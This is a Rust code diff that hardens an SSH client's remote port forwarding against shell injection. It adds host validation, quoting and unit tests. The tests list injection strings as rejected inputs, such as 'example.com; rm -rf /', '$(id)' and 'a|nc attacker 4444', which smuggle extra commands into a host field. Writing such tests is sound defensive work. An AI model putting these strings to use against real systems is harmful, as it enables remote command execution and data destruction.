@@ -79,6 +79,7 @@ impl PortForwarder for SshClient {
         &self,
         forward: PortForward,
     ) -> Result<Arc<ForwardHandle>, ForwardError> {
+        validate_forward(&forward)?;
         let client = self
             .inner()
             .ok_or(ForwardError::Ssh(SshError::NotConnected))?;
@@ -211,9 +212,12 @@ impl PortForwarder for SshClient {
 
                     // Try to set up a reverse tunnel using SSH command
                     // This requires socat or similar on the remote host
+                    // local_host is validated by validate_forward (no shell
+                    // metacharacters) and additionally single-quoted here as
+                    // defence in depth: this string is executed by a remote shell.
                     let cmd = format!(
-                        "socat TCP-LISTEN:{},fork,reuseaddr TCP:{}:{} 2>/dev/null || \
-                         nc -l -p {} -c 'nc {} {}' 2>/dev/null || \
+                        "socat TCP-LISTEN:{},fork,reuseaddr TCP:'{}':{} 2>/dev/null || \
+                         nc -l -p {} -c 'nc '\''{}'\'' {}' 2>/dev/null || \
                          echo 'Remote forwarding requires socat or netcat on remote host'",
                         remote_port, local_host, local_port, remote_port, local_host, local_port
                     );
@@ -461,4 +465,136 @@ async fn handle_socks5_connection(
     }
 
     Ok(())
+}
+
+/// Validate a port-forward configuration before it is used.
+///
+/// The remote-forward path interpolates `local_host` into a command executed
+/// by a shell on the SSH server, so the host must never contain shell
+/// metacharacters, whitespace, quotes or option-like leading dashes. The
+/// same check is applied to local forwards for consistency, and zero ports
+/// are rejected everywhere.
+fn validate_forward(forward: &PortForward) -> Result<(), ForwardError> {
+    let invalid = |msg: &str| ForwardError::InvalidConfig(msg.to_string());
+    match forward {
+        PortForward::Local {
+            local_port,
+            remote_host,
+            remote_port,
+        } => {
+            if *local_port == 0 || *remote_port == 0 {
+                return Err(invalid("forward ports must be non-zero"));
+            }
+            if !is_valid_forward_host(remote_host) {
+                return Err(invalid("invalid remote host for port forward"));
+            }
+        }
+        PortForward::Remote {
+            remote_port,
+            local_host,
+            local_port,
+        } => {
+            if *remote_port == 0 || *local_port == 0 {
+                return Err(invalid("forward ports must be non-zero"));
+            }
+            if !is_valid_forward_host(local_host) {
+                return Err(invalid("invalid local host for port forward"));
+            }
+        }
+        PortForward::Dynamic { local_port } => {
+            if *local_port == 0 {
+                return Err(invalid("forward ports must be non-zero"));
+            }
+        }
+    }
+    Ok(())
+}
+
+/// Accept only IP literals and DNS-style hostnames. Anything containing shell
+/// metacharacters (`;`, `|`, `&`, `$`, backticks, quotes, whitespace, `/`,
+/// `,`, parentheses, ...) is rejected.
+fn is_valid_forward_host(host: &str) -> bool {
+    if host.is_empty() || host.len() > 253 {
+        return false;
+    }
+    // IP literals (v4 or v6). A colon means it must be a valid IPv6 literal.
+    if host.parse::<std::net::IpAddr>().is_ok() {
+        return true;
+    }
+    if host.contains(':') {
+        return false;
+    }
+    let host = host.strip_suffix('.').unwrap_or(host);
+    if host.is_empty() {
+        return false;
+    }
+    host.split('.').all(|label| {
+        !label.is_empty()
+            && label.len() <= 63
+            && !label.starts_with('-')
+            && !label.ends_with('-')
+            && label
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || c == '-' || c == '_')
+    })
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn valid_forward_hosts() {
+        for host in [
+            "localhost",
+            "example.com",
+            "a-b.internal.example.",
+            "192.168.1.10",
+            "::1",
+            "2001:db8::1",
+        ] {
+            assert!(is_valid_forward_host(host), "{host} should be valid");
+        }
+    }
+
+    #[test]
+    fn shell_injection_hosts_rejected() {
+        for host in [
+            "example.com; rm -rf /",
+            "$(id)",
+            "`id`",
+            "a|nc attacker 4444",
+            "a&&id",
+            "a b",
+            "a'b",
+            "a\"b",
+            "-oProxyCommand=id",
+            "host/path",
+            "host,fork",
+            "",
+            ".example.com",
+            "example..com",
+            "exa mple.com",
+            "host:notaport",
+        ] {
+            assert!(!is_valid_forward_host(host), "{host:?} should be rejected");
+        }
+    }
+
+    #[test]
+    fn validate_forward_rejects_zero_ports_and_bad_hosts() {
+        assert!(validate_forward(&PortForward::Remote {
+            remote_port: 8080,
+            local_host: "127.0.0.1; id".to_string(),
+            local_port: 80,
+        })
+        .is_err());
+        assert!(validate_forward(&PortForward::Dynamic { local_port: 0 }).is_err());
+        assert!(validate_forward(&PortForward::Local {
+            local_port: 8080,
+            remote_host: "example.com".to_string(),
+            remote_port: 443,
+        })
+        .is_ok());
+    }
 }
